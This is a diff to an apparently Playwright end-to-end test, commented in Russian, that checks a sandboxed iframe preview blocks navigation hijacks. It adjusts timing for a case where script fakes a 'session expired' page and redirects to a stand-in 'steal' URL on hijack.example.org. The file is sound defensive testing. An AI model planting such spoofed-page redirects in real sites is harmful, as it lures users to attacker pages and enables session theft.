@@ -274,7 +274,7 @@ const HIJACKS = {
   'после document.open()': {
     code: `document.open()
 document.write('<h1>Сессия истекла</h1>')
-setTimeout(() => { location.href = 'https://hijack.example.org/steal?x=1' }, 50)`,
+setTimeout(() => { location.href = 'https://hijack.example.org/steal?x=1' }, 1000)`,
     keeps: false,
   },
 }
@@ -299,8 +299,10 @@ for (const [when, { code, keeps }] of Object.entries(HIJACKS)) {
     const frame = page.frameLocator('iframe[data-sandbox-preview]')
     if (keeps) await expect(frame.getByRole('heading', { name: 'Карточки' })).toBeVisible()
     else await expect(frame.getByRole('heading', { name: 'Сессия истекла' })).toBeVisible()
-    // Времени с запасом: переход и запрос уходят сразу, а не через секунды
-    await page.waitForTimeout(800)
+    // Времени с запасом: переход и запрос уходят сразу, а не через секунды. После document.open()
+    // уход отложен на секунду: Chromium на Linux сразу заменяет документ страницей ошибки
+    // заблокированного перехода, и заголовок без задержки не успеть увидеть
+    await page.waitForTimeout(keeps ? 800 : 1800)
     expect(asked).toEqual([])
     await expect(frame.getByText('чужая страница')).toHaveCount(0)
     await expect(page).toHaveURL(new RegExp(`/blocks/${KEY}$`))
